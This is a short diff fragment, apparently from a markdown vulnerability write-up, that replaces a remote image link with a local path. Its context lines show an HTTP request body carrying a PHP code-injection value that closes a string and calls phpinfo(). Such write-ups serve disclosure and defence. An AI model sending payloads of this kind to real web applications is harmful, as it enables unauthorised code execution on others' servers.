@@ -30,4 +30,4 @@ Accept-Encoding: gzip, deflate, br, zstd
 notify1=1";phpinfo();;//&notify2=2&notify3=3
 ```
 
-![image-20240614211549684](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406142115738.png)
+![image-20240614211549684](images/ARjh0202406142115738.png)
